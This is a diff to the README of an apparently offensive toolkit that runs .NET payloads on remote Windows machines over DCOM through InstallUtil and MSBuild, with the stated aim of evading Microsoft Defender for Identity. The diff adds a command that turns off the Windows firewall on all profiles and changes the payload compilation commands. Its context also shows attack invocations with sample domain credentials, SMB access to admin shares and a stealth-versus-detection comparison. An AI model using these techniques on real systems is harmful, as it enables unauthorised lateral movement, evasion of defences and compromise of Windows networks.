@@ -15,8 +15,7 @@ A toolkit for loading and executing .NET assemblies on remote Windows systems vi
   - [Method 2: DCOM + InstallUtil + Temp File](#method-2-dcom--installutil--temp-file)
   - [Method 3: DCOM + MSBuild + UNC](#method-3-dcom--msbuild--unc-no-file-on-target)
   - [Method 4: DCOM + MSBuild + Temp File](#method-4-dcom--msbuild--temp-file)
-  - [Method 5: Pure Reflective CLR Hosting](#method-5-pure-reflective-clr-hosting-experimental)
-  - [Method 6: DCOM Direct Command](#method-6-dcom-direct-command-execution)
+  - [Method 5: DCOM Direct Command](#method-6-dcom-direct-command-execution)
 - [Hardlink Attack Flow](#hardlink-attack-flow)
 - [Detection Comparison](#detection-comparison)
 - [Troubleshooting](#troubleshooting)
@@ -74,29 +73,6 @@ The primary scenario demonstrated is bypassing Microsoft Defender for Identity (
 
 ---
 
-## Files Description
-
-```
-dcom_dotnet_loader/
-│
-├── README.md                    # This documentation
-│
-├── Python Scripts
-│   ├── dcom_loader_working.py   # Main working implementation (recommended)
-│   ├── loader.py                # Full implementation with CLR reflection
-│   ├── clr_interfaces.py        # CLR hosting interface definitions
-│   └── dcom_dotnet_loader.py    # Core DCOM loader module
-│
-├── Payload Templates
-│   ├── hardlink.cs              # Simple hardlink creator (EXE)
-│   ├── payload_installutil.cs   # InstallUtil-compatible payload (DLL)
-│   └── payload_msbuild.csproj   # MSBuild inline task (no compilation needed)
-│
-└── dcom_dotnet_loader.zip       # Complete package
-```
-
----
-
 ## Requirements
 
 ### Attacker Machine
@@ -120,6 +96,10 @@ pip3 install smbprotocol
 - DCOM enabled (default)
 - RPC port 135 accessible
 - SMB port 445 accessible (for file operations)
+***For testing, rpc is required to open***
+```bash
+Set-NetFirewallProfile -Profile Domain,Public,Private -Enabled False 
+```
 
 ### Credentials
 
@@ -150,29 +130,23 @@ python3 dcom_loader_working.py --help
 
 ```bash
 # On Windows (attacker machine)
-C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe ^
-    /target:exe ^
-    /platform:x64 ^
-    /optimize ^
-    /out:hardlink.exe ^
-    hardlink.cs
+C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe /target:exe /platform:x64 /optimize /out:hardlink.exe .\payload\hardlink.cs
 ```
 
 ### Option B: InstallUtil DLL (Recommended)
 
 ```bash
 # On Windows (attacker machine)
-C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe ^
-    /target:library ^
-    /platform:x64 ^
-    /r:System.Configuration.Install.dll ^
-    /out:payload.dll ^
-    payload_installutil.cs
+C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe /target:library /platform:x64 /r:System.Configuration.Install.dll /out:load.dll .\payload\payload_installutil.cs
+```
+or for debugging dll
+```bash
+C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe /target:library /platform:x64 /r:System.Configuration.Install.dll /out:load.dll .\payload\payload_installutil_debug.cs
 ```
 
 ### Option C: MSBuild (No Compilation Needed)
 
-The `payload_msbuild.csproj` file contains inline C# code that MSBuild compiles and executes at runtime. No pre-compilation required.
+The `msbuild.csproj` file contains inline C# code that MSBuild compiles and executes at runtime. No pre-compilation required.
 
 ### Cross-Compile on Linux (using Mono)
 
@@ -290,48 +264,7 @@ python3 dcom_loader_working.py 192.168.1.10 -d CORP -u administrator -p 'P@ssw0r
 
 ---
 
-### Method 5: Pure Reflective CLR Hosting (Experimental)
-
-**Best for:** Maximum stealth - no LOLBins, pure memory execution
-
-**Note:** This method is experimental and may not work on all targets due to complex DCOM marshaling requirements.
-
-```bash
-python3 dcom_loader_working.py 192.168.1.10 \
-    -d CORP \
-    -u administrator \
-    -p 'P@ssw0rd' \
-    -a payload.dll \
-    -m reflective
-```
-
-**What happens:**
-```
-1. DCOM connects to target
-2. CoCreateInstance(CLRMetaHost)
-3. ICLRMetaHost::GetRuntime("v4.0.30319")
-4. ICLRRuntimeInfo::GetInterface(ICorRuntimeHost)
-5. ICorRuntimeHost::Start()
-6. ICorRuntimeHost::GetDefaultDomain() → _AppDomain
-7. _AppDomain::Load_3(byte[]) → _Assembly
-8. _Assembly::get_EntryPoint() → _MethodInfo
-9. _MethodInfo::Invoke_3(null, null) → Execute
-```
-
-**Advantages:**
-- No InstallUtil, MSBuild, or other LOLBins
-- No file on disk
-- No common command-line patterns
-- Assembly loaded directly into memory via DCOM
-
-**Challenges:**
-- Complex SAFEARRAY marshaling over DCOM
-- Interface-specific NDR encoding
-- May require custom Impacket extensions
-
----
-
-### Method 6: DCOM Direct Command Execution
+### Method 5: DCOM Direct Command Execution
 
 **Best for:** Quick command execution without payloads
 
@@ -400,34 +333,7 @@ smbclient //192.168.1.10/C$ -U 'CORP\administrator%P@ssw0rd' -c \
 | InstallUtil + Temp | ⚠️ Brief | ❌ No | InstallUtil | Yes | 🟡 Medium |
 | MSBuild + UNC | ❌ No | ❌ No | MSBuild | Yes | 🟡 Medium |
 | MSBuild + Temp | ⚠️ Brief | ❌ No | MSBuild | Yes | 🟡 Medium |
-| Reflective CLR | ❌ No | ❌ No | ❌ None | ❌ No | 🟢 Low |
 | Direct Command | ❌ No | Optional | Varies | Yes | 🔴 High |
-
-### Detection Artifacts by Method
-
-**InstallUtil Method:**
-```
-Process: InstallUtil.exe
-Parent: mmc.exe (or other DCOM host)
-Command: InstallUtil.exe /logfile= /LogToConsole=false /U <path>
-Network: SMB to attacker (if UNC)
-```
-
-**MSBuild Method:**
-```
-Process: MSBuild.exe
-Parent: mmc.exe (or other DCOM host)
-Command: MSBuild.exe <path>.csproj
-Network: SMB to attacker (if UNC)
-```
-
-**Reflective Method:**
-```
-Process: None (runs in DCOM host)
-Parent: N/A
-Command: None
-Network: DCOM/RPC only
-```
 
 ---
 
